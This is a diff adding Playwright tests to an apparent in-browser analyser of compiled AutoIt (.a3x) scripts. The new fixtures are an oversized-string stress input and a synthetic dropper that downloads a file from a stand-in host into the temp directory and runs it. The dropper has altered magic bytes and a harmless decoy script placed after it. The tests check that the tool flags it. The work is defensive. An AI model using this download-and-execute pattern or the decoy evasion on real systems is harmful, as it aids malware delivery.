@@ -63,6 +63,25 @@ function injected(): Uint8Array {
   ]) })]);
 }
 
+// One string token of 16 Mi characters, `a` and a NUL repeated.
+function bigString(): Uint8Array {
+  const n = 16 * 1024 * 1024 - 8;
+  const k = n & 0xFFFF;
+  const unit = Uint8Array.of(0x61 ^ (k & 0xFF), k >> 8, k & 0xFF, k >> 8);
+  const head = B.concat([B.u32(1), Uint8Array.of(0x36), B.u32(n), unit]);
+  return B.script('EA06', [filled(head, n * 2 - unit.length, unit.length, Uint8Array.of(0x7F))]);
+}
+// A dropper whose magic was changed, then a decoy that reads.
+function decoyAfter(): Uint8Array {
+  const evil = B.script('EA06', [B.entry('EA06', { data: B.tokens([
+    [{ fn: 'InetGet' }, { op: '(' }, { s: 'http://payload.example.invalid/a.exe' }, { op: ',' }, { mac: 'TempDir' }, { op: '&' }, { s: '\\a.exe' }, { op: ')' }],
+    [{ fn: 'Run' }, { op: '(' }, { mac: 'TempDir' }, { op: '&' }, { s: '\\a.exe' }, { op: ')' }],
+  ]) })]);
+  evil.set(B.ascii('XU3!'), 16);
+  const decoy = B.script('EA06', [B.entry('EA06', { data: B.tokens([[{ fn: 'MsgBox' }, { op: '(' }, { n: 0 }, { op: ',' }, { s: 'hello' }, { op: ')' }]]) })]);
+  return B.concat([evil, decoy]);
+}
+
 async function settle(page: Page): Promise<void> {
   await page.waitForFunction(() => {
     const a = (window as any).app;
@@ -130,6 +149,24 @@ test.describe('Hostile compiled AutoIt scripts in the page', () => {
     const item = f.inner!.items.find((i: any) => i.path === 'script.au3')!;
     expect(item.status).toBe('done');
     expect(['high', 'critical']).toContain(item.tier);
+  });
+
+  test('one string of 16 Mi control characters: its head shown, its value beside the script, in seconds', async ({ page }) => {
+    const { ms, heapMb } = await load(page, bigString(), 'bigstr.a3x');
+    expect(ms).toBeLessThan(30_000);
+    if (heapMb) expect(heapMb).toBeLessThan(1500);
+    const f = await dumpFindings(page);
+    expect(f.inner!.items.map((i: any) => i.path).slice(0, 2)).toEqual(['script.au3', 'strings.txt']);
+    expect(JSON.stringify(f.iocs)).toContain('1 string longer than 1,048,576 characters as written');
+  });
+
+  test('a decoy after the real script in a bare .a3x: both read, the dropper rated, two scripts said', async ({ page }) => {
+    await load(page, decoyAfter(), 'decoy.a3x');
+    const f = await dumpFindings(page);
+    const item = f.inner!.items.find((i: any) => i.path === 'script.au3')!;
+    expect(item.tier).toBe('high');
+    expect(f.inner!.items.map((i: any) => i.path)).toContain('script-2.au3');
+    expect(JSON.stringify(f.iocs)).toContain('Compiled AutoIt data holds more than one script');
   });
 
   test('line breaks in strings and names: the shown script has the program\'s lines, the names marked and rated', async ({ page }) => {
